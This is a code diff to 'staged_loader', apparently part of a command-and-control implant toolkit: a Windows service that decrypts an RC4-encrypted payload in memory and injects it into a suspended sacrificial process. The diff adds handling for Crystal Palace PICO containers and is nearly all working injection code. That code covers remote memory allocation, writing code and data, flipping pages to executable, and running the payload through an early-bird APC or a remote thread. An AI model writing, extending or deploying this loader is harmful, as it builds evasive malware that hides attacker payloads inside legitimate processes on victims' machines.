@@ -1,6 +1,7 @@
 /*
  * staged_loader (stage) - Windows service that early-bird injects an
- * RC4-encrypted Donut sRDI blob into a sacrificial process.
+ * RC4-encrypted Donut sRDI blob or Crystal Palace PICO container into a
+ * sacrificial process.
  *
  * This translation unit is compiled as an in-memory-only DLL: the stager
  * executable (stager.c) carries it RC4-encrypted in RCDATA resources,
@@ -63,6 +64,7 @@
 #include "api.h"
 #include "config.h"
 #include "ntsys.h"
+#include "pico_container.h"
 #include "stage_abi.h"
 #include "util/rc4.h"
 #include "wide.h"
@@ -593,6 +595,66 @@ static DWORD inject_fail(PROCESS_INFORMATION *pi, void *base, DWORD err) {
   return err;
 }
 
+#if defined(_WIN64)
+static int classify_pico_payload(const unsigned char *payload,
+                                 size_t payload_len, pico_header *pico) {
+  if (pico_container_parse(payload, payload_len, pico)) {
+    return 1;
+  }
+  if (pico_container_looks_like(payload, payload_len)) {
+    return -1;
+  }
+  return 0;
+}
+
+static DWORD prepare_pico_buffers(const unsigned char *payload,
+                                  size_t payload_len, const pico_header *pico,
+                                  SIZE_T code_base, SIZE_T data_base,
+                                  unsigned char **code_out,
+                                  unsigned char **data_out) {
+  SIZE_T code_len = (SIZE_T)pico->code_length;
+  SIZE_T data_len = pico->data_length > 0 ? (SIZE_T)pico->data_length : 1;
+  unsigned char *code;
+  unsigned char *data;
+  pico_import_ops ops;
+
+  *code_out = NULL;
+  *data_out = NULL;
+  code = (unsigned char *)c2_win_alloc(NULL, code_len, PAGE_READWRITE);
+  data = (unsigned char *)c2_win_alloc(NULL, data_len, PAGE_READWRITE);
+  if (code == NULL || data == NULL) {
+    if (code != NULL)
+      c2_win_free(code);
+    if (data != NULL)
+      c2_win_free(data);
+    return ERROR_NOT_ENOUGH_MEMORY;
+  }
+  SecureZeroMemory(code, code_len);
+  SecureZeroMemory(data, data_len);
+  if (wl_pico_import_ops(&ops) != 0 ||
+      pico_container_apply_at(payload, payload_len, code, code_len, data,
+                              data_len, code_base, data_base, &ops) != 0) {
+    c2_win_free(code);
+    c2_win_free(data);
+    return ERROR_BAD_FORMAT;
+  }
+  *code_out = code;
+  *data_out = data;
+  return NO_ERROR;
+}
+
+static DWORD inject_pico_fail(PROCESS_INFORMATION *pi, void *base,
+                              unsigned char *code, unsigned char *data,
+                              DWORD err) {
+  if (code != NULL)
+    c2_win_free(code);
+  if (data != NULL)
+    c2_win_free(data);
+  return inject_fail(pi, base, err);
+}
+
+#endif
+
 /*
  * do_inject_apc spawns the sacrificial process suspended and early-bird
  * injects the decrypted blob (QueueUserAPC). Returns NO_ERROR on success, or
@@ -600,6 +662,92 @@ static DWORD inject_fail(PROCESS_INFORMATION *pi, void *base, DWORD err) {
  * inside it. This is the default path.
  */
 #ifndef CLASSIC_INJECT
+#if defined(_WIN64)
+static DWORD do_inject_pico_apc(PROCESS_INFORMATION *pi,
+                                const unsigned char *payload,
+                                size_t payload_len, const pico_header *pico,
+                                FARPROC sleep_fn) {
+  unsigned char tramp[32];
+  unsigned char *base = NULL;
+  unsigned char *code = NULL;
+  unsigned char *data = NULL;
+  SYSTEM_INFO si;
+  SIZE_T tramp_len, code_len, code_off, code_end, data_len, data_off, total;
+  uintptr_t remote_code, remote_data;
+  DWORD err;
+
+  GetSystemInfo(&si);
+  SIZE_T page = si.dwPageSize != 0 ? (SIZE_T)si.dwPageSize : 4096u;
+  tramp_len = build_trampoline(tramp, 0, 0, 0);
+  code_off = (tramp_len + 0xF) & ~(SIZE_T)0xF;
+  code_len = (SIZE_T)pico->code_length;
+  if (code_len > (SIZE_T)-1 - code_off) {
+    return inject_fail(pi, NULL, ERROR_BAD_LENGTH);
+  }
+  code_end = code_off + code_len;
+  if (code_end > (SIZE_T)-1 - (page - 1)) {
+    return inject_fail(pi, NULL, ERROR_BAD_LENGTH);
+  }
+  data_off = ((code_end + page - 1) / page) * page;
+  data_len = pico->data_length > 0 ? (SIZE_T)pico->data_length : 1;
+  if (data_off > (SIZE_T)-1 - data_len) {
+    return inject_fail(pi, NULL, ERROR_BAD_LENGTH);
+  }
+  total = data_off + data_len;
+  if (!inj_alloc_rw(pi->hProcess, total, &base)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+#if INJECT_DEBUG_CHILD
+  g_inject_base = base;
+  g_inject_size = total;
+#endif
+  remote_code = (uintptr_t)base + code_off;
+  remote_data = (uintptr_t)base + data_off;
+  err = prepare_pico_buffers(payload, payload_len, pico, remote_code,
+                             remote_data, &code, &data);
+  if (err != NO_ERROR) {
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  if (!inj_write(pi->hProcess, (void *)remote_code, code, code_len)) {
+    err = GetLastError();
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  if (!inj_write(pi->hProcess, (void *)remote_data, data, data_len)) {
+    err = GetLastError();
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  c2_win_free(code);
+  c2_win_free(data);
+  code = NULL;
+  data = NULL;
+  tramp_len = build_trampoline(
+      tramp, (uintptr_t)base,
+      (uintptr_t)(remote_code + (uintptr_t)pico->entry_address),
+      (uintptr_t)sleep_fn);
+  if (!inj_write(pi->hProcess, base, tramp, tramp_len)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  if (!inj_protect_rx(pi->hProcess, base, data_off)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  if (!inj_queue_apc(pi->hThread, base)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  if (ResumeThread(pi->hThread) == (DWORD)-1) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  CloseHandle(pi->hThread);
+  pi->hThread = NULL;
+  return verify_child(pi);
+}
+
+#endif
+
 static DWORD do_inject_apc(const unsigned char *payload, size_t payload_len) {
   PROCESS_INFORMATION pi;
   unsigned char tramp[32];
@@ -608,7 +756,18 @@ static DWORD do_inject_apc(const unsigned char *payload, size_t payload_len) {
   unsigned char *blob_addr;
   FARPROC sleep_fn;
   DWORD err;
+#if defined(_WIN64)
+  pico_header pico;
+  int pico_kind;
 
+  pico_kind = classify_pico_payload(payload, payload_len, &pico);
+  if (pico_kind < 0) {
+    return ERROR_BAD_FORMAT;
+  }
+  if (pico_kind > 0 && pico_container_has_imports(payload, payload_len)) {
+    return ERROR_BAD_FORMAT;
+  }
+#endif
   err = spawn_sacrificial(&pi);
   if (err != NO_ERROR) {
     return err;
@@ -620,6 +779,11 @@ static DWORD do_inject_apc(const unsigned char *payload, size_t payload_len) {
    * removes the GetModuleHandleW/GetProcAddress pair, which only served to
    * advertise the import the trampoline needs. */
   sleep_fn = (FARPROC)(uintptr_t)(void *)c2_wa.sleep;
+#if defined(_WIN64)
+  if (pico_kind > 0) {
+    return do_inject_pico_apc(&pi, payload, payload_len, &pico, sleep_fn);
+  }
+#endif
 
   tramp_len = build_trampoline(tramp, 0, 0, 0); /* size probe */
   blob_off = (tramp_len + 0xF) & ~(size_t)0xF;
@@ -692,16 +856,103 @@ static DWORD do_inject_apc(const unsigned char *payload, size_t payload_len) {
 #endif
 
 #ifdef CLASSIC_INJECT
+#if defined(_WIN64)
+static DWORD do_inject_pico_ct(PROCESS_INFORMATION *pi,
+                               const unsigned char *payload, size_t payload_len,
+                               const pico_header *pico) {
+  unsigned char *base = NULL;
+  unsigned char *code = NULL;
+  unsigned char *data = NULL;
+  HANDLE remote;
+  SYSTEM_INFO si;
+  SIZE_T page, code_len, code_alloc, data_len, total;
+  DWORD err;
+
+  GetSystemInfo(&si);
+  page = si.dwPageSize != 0 ? (SIZE_T)si.dwPageSize : 4096u;
+  code_len = (SIZE_T)pico->code_length;
+  if (code_len > (SIZE_T)-1 - (page - 1)) {
+    return inject_fail(pi, NULL, ERROR_BAD_LENGTH);
+  }
+  code_alloc = ((code_len + page - 1) / page) * page;
+  data_len = pico->data_length > 0 ? (SIZE_T)pico->data_length : 1;
+  if (code_alloc == 0 || code_alloc > (SIZE_T)-1 - data_len) {
+    return inject_fail(pi, NULL, ERROR_BAD_LENGTH);
+  }
+  total = code_alloc + data_len;
+  if (!inj_alloc_rw(pi->hProcess, total, &base)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+#if INJECT_DEBUG_CHILD
+  g_inject_base = base;
+  g_inject_size = total;
+#endif
+  err = prepare_pico_buffers(
+      payload, payload_len, pico, (SIZE_T)(uintptr_t)base,
+      (SIZE_T)(uintptr_t)(base + code_alloc), &code, &data);
+  if (err != NO_ERROR) {
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  if (!inj_write(pi->hProcess, base, code, code_len)) {
+    err = GetLastError();
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  if (!inj_write(pi->hProcess, base + code_alloc, data, data_len)) {
+    err = GetLastError();
+    return inject_pico_fail(pi, base, code, data, err);
+  }
+  c2_win_free(code);
+  c2_win_free(data);
+  code = NULL;
+  data = NULL;
+  if (!inj_protect_rx(pi->hProcess, base, code_alloc)) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  remote = inj_create_thread(pi->hProcess, base + pico->entry_address);
+  if (remote == NULL) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  CloseHandle(remote);
+  if (ResumeThread(pi->hThread) == (DWORD)-1) {
+    err = GetLastError();
+    return inject_fail(pi, base, err);
+  }
+  CloseHandle(pi->hThread);
+  pi->hThread = NULL;
+  return verify_child(pi);
+}
+
+#endif
+
 static DWORD do_inject_ct(const unsigned char *payload, size_t payload_len) {
   PROCESS_INFORMATION pi;
   unsigned char *base = NULL;
   HANDLE remote;
   DWORD err;
+#if defined(_WIN64)
+  pico_header pico;
+  int pico_kind;
 
+  pico_kind = classify_pico_payload(payload, payload_len, &pico);
+  if (pico_kind < 0) {
+    return ERROR_BAD_FORMAT;
+  }
+  if (pico_kind > 0 && pico_container_has_imports(payload, payload_len)) {
+    return ERROR_BAD_FORMAT;
+  }
+#endif
   err = spawn_sacrificial(&pi);
   if (err != NO_ERROR) {
     return err;
   }
+#if defined(_WIN64)
+  if (pico_kind > 0) {
+    return do_inject_pico_ct(&pi, payload, payload_len, &pico);
+  }
+#endif
 
   if (!inj_alloc_rw(pi.hProcess, payload_len, &base)) {
     err = GetLastError();
